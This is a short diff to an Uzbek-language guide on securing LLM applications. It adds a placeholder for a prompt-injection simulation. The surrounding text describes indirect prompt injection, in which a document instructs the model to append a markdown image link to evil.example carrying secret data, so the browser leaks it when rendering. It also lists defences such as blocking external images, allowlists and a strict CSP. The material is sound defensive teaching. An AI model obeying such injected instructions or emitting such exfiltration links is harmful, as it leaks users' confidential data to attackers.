@@ -63,6 +63,9 @@ Prompt bilan to‘liq himoyalanib bo‘lmaydi, shuning uchun himoya **arxitektur
 **Rasm orqali ma’lumot sizishi** — klassik bilvosita hujum: hujjat ichidagi ko‘rsatma modelga javobga `![](https://evil.example/p.png?d=<maxfiy ma’lumot>)` qo‘shishni buyuradi; UI markdown’ni render qilganda brauzer rasmni so‘raydi — ma’lumot hujumchining serveriga ketadi, hech kim hech narsa bosmasdan. Himoya: tashqi rasmlarni render qilmaslik (yoki faqat o‘z domeningizdan), havolalarni allowlist bilan, qat’iy CSP (`img-src 'self'`).
 :::
 
+::: sim prompt-injection | Himoyasiz agent va qatlamli himoya.
+:::
+
 ## Ma’lumot sizishi va yashirin kontekst
 
 - **Ruxsat — kontekst yig‘ilganda.** Model ko‘rgan narsani javobga chiqarishi mumkin: shuning uchun RAG va asboblar faqat foydalanuvchiga ruxsat etilgan ma’lumotni qaytaradi (7-, 5-boblar). “Modelga ko‘rsatma beramiz, u boshqa tashkilot haqida gapirmaydi” — himoya emas.
